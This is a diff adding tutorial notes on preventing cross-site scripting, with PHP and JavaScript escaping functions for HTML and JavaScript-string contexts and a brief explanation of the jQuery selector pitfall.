+example: <?php echo htmlentities($input, ENT_QUOTES, 'UTF-8');?>
+
+When in JS string context, we need to Unicode-escape input as already described. PHP does not provide an API to Unicode-escape a string.
+To do that in PHP:
+<?php
+function jsEscape($str) {
+    $output = '';
+    $str = str_split($str);
+    for($i=0;$i<count($str);$i++) {
+        $chrNum = ord($str[$i]);
+        $chr = $str[$i];
+        if($chrNum === 226) {
+            if(isset($str[$i+1]) && ord($str[$i+1]) === 128) {
+                if(isset($str[$i+2]) && ord($str[$i+2]) === 168) {
+                    $output .= '\u2028';
+                    $i += 2;
+                    continue;
+                }
+                if(isset($str[$i+2]) && ord($str[$i+2]) === 169) {
+                    $output .= '\u2029';
+                    $i += 2;
+                    continue;
+                }
+            }
+        }
+        switch($chr) {
+            case "'":
+            case '"':
+            case "\n";
+            case "\r";
+            case "&";
+            case "\\";
+            case "<":
+            case ">":
+                $output .= sprintf("\\u%04x", $chrNum);
+            break;
+            default:
+                $output .= $str[$i];
+            break;
+    }
+    }
+    return $output;
+}
+?>
+
+Usage of the jsEscape function in PHP:
+<script>x = '<?php echo jsEscape($_GET['x'])?>';</script>
+
+We could also use a template engine
+
+Prevent XSS Client-Side in JS
+----------------------------
+To escape user input in an HTML context in JS, we need our own HTML encoder because JS does not provide an API to encode HTML.
+
+Basic JS code that converts string to HTML entities:
+function htmlEncode(str){
+    return String(str).replace(/[^\w. ]/gi, function(c){
+        return '&#'+c.charCodeAt(0)+';';
+    });
+}
+
+Usage: <script>document.body.innerHTML = htmlEncode(untrustedValue)</script>
+
+If our input is inside a JS string, we need an encoder that performs Unicode escaping:
+function jsEscape(str){
+    return String(str).replace(/[^\w. ]/gi, function(c){
+        return '\\u'+('0000'+c.charCodeAt(0).toString(16)).slice(-4);
+    });
+}
+
+Usage: <script>document.write('<script>x="'+jsEscape(untrustedValue)+'";<\/script>')</script>
+
+Prevent XSS in jQuery
+--------------------
+The most common form of XSS in jQuery is when we pass user input to a jQuery selector. Web developers would often use location.hash and pass it to the selector which would cause XSS as jQuery would render the HTML. jQuery recognized this issue and patched their selector logic to check if input begins with a hash. Now jQuery will only render HTML if the firrst character is a <. If we pass untrusted data to the jQuery selector, ensure we correctly escape the value using the jsEscape function.
+
+Mitigatin XSS using CSP (Completed above)
